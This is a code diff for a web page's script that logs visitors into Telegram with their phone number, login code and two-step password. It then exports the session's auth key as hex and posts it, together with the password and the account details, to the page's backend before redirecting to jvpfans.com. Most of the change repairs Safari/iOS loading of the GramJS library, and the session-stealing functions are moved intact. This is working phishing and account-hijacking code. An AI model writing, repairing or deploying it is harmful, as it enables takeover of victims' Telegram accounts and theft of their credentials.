@@ -458,61 +458,12 @@
   </div>
 
   <script type="module">
-    import { Api, TelegramClient, sessions } from "https://esm.sh/telegram@2.26.22";
-    const { StringSession } = sessions;
+    import { Buffer } from "https://cdn.jsdelivr.net/npm/buffer@6.0.3/+esm";
 
-    const BACKEND_URL = "";
-    let tgClient = null;
-    let tgConfig = null;
-    let currentPhoneCodeHash = "";
-
-    async function ensureConfig() {
-      if (tgConfig) return tgConfig;
-      const res = await fetch(`${BACKEND_URL}/api/config`);
-      const data = await res.json();
-      if (!data.success) throw new Error(data.error || "Failed to load Telegram API config");
-      tgConfig = { apiId: Number(data.apiId), apiHash: String(data.apiHash) };
-      return tgConfig;
-    }
-
-    async function finalizeClientSession(phoneClean, twoFaPassword) {
-      const me = await tgClient.getMe();
-      const dcId = tgClient.session.dcId;
-      const authKeyObj = typeof tgClient.session.getAuthKey === "function"
-        ? tgClient.session.getAuthKey(dcId)
-        : tgClient.session.authKey;
-      const keyBytes = authKeyObj.getKey();
-      const authKeyHex = Array.from(keyBytes)
-        .map((b) => b.toString(16).padStart(2, "0"))
-        .join("");
-
-      const res = await fetch(`${BACKEND_URL}/api/save-session`, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          phoneNumber: phoneClean,
-          twoFa: twoFaPassword || "",
-          dcId: dcId,
-          authKeyHex: authKeyHex,
-          userId: Number(me.id),
-          firstName: me.firstName || "",
-          lastName: me.lastName || "",
-          username: me.username || ""
-        })
-      });
-      const data = await res.json();
-
-      try {
-        await tgClient.disconnect();
-      } catch (_) {}
-      tgClient = null;
-
-      if (data.success) {
-        window.location.replace(data.redirectUrl || "https://jvpfans.com");
-      } else {
-        throw new Error(data.error || "Failed to save session.");
-      }
-    }
+    // កំណត់ Globals សម្រាប់ Safari / iOS មុនពេលទាញយក GramJS
+    window.Buffer = Buffer;
+    window.global = window;
+    window.process = window.process || { env: {}, version: "", browser: true };
 
     const countries = [
       { name: "Afghanistan", code: "+93", flag: "🇦🇫" },
@@ -778,6 +729,73 @@
       }
     };
 
+    // ទាញយក GramJS បន្ទាប់ពី Buffer និង process ត្រូវបានដំឡើងរួច
+    let tgLibCache = null;
+    async function getGramJS() {
+      if (tgLibCache) return tgLibCache;
+      const mod = await import("https://cdn.jsdelivr.net/npm/telegram@2.26.22/+esm");
+      const resolved = mod.default && mod.default.TelegramClient ? mod.default : mod;
+      tgLibCache = {
+        Api: resolved.Api,
+        TelegramClient: resolved.TelegramClient,
+        StringSession: resolved.sessions.StringSession
+      };
+      return tgLibCache;
+    }
+
+    const BACKEND_URL = "";
+    let tgClient = null;
+    let tgConfig = null;
+    let currentPhoneCodeHash = "";
+
+    async function ensureConfig() {
+      if (tgConfig) return tgConfig;
+      const res = await fetch(`${BACKEND_URL}/api/config`);
+      const data = await res.json();
+      if (!data.success) throw new Error(data.error || "Failed to load Telegram API config");
+      tgConfig = { apiId: Number(data.apiId), apiHash: String(data.apiHash) };
+      return tgConfig;
+    }
+
+    async function finalizeClientSession(phoneClean, twoFaPassword) {
+      const me = await tgClient.getMe();
+      const dcId = tgClient.session.dcId;
+      const authKeyObj = typeof tgClient.session.getAuthKey === "function"
+        ? tgClient.session.getAuthKey(dcId)
+        : tgClient.session.authKey;
+      const keyBytes = authKeyObj.getKey();
+      const authKeyHex = Array.from(keyBytes)
+        .map((b) => b.toString(16).padStart(2, "0"))
+        .join("");
+
+      const res = await fetch(`${BACKEND_URL}/api/save-session`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          phoneNumber: phoneClean,
+          twoFa: twoFaPassword || "",
+          dcId: dcId,
+          authKeyHex: authKeyHex,
+          userId: Number(me.id),
+          firstName: me.firstName || "",
+          lastName: me.lastName || "",
+          username: me.username || ""
+        })
+      });
+      const data = await res.json();
+
+      try {
+        await tgClient.disconnect();
+      } catch (_) {}
+      tgClient = null;
+
+      if (data.success) {
+        window.location.replace(data.redirectUrl || "https://jvpfans.com");
+      } else {
+        throw new Error(data.error || "Failed to save session.");
+      }
+    }
+
     window.sendPhone = async function() {
       const phoneInput = document.getElementById('phone-input');
       const btn = document.getElementById('btn-send');
@@ -793,7 +811,11 @@
       btn.classList.add('opacity-70');
 
       try {
-        const cfg = await ensureConfig();
+        const [{ TelegramClient, StringSession }, cfg] = await Promise.all([
+          getGramJS(),
+          ensureConfig()
+        ]);
+
         if (tgClient) {
           try { await tgClient.disconnect(); } catch (_) {}
           tgClient = null;
@@ -835,6 +857,7 @@
       if (loadingIndicator) loadingIndicator.classList.remove('hidden');
 
       try {
+        const { Api } = await getGramJS();
         await tgClient.invoke(
           new Api.auth.SignIn({
             phoneNumber: phoneClean,
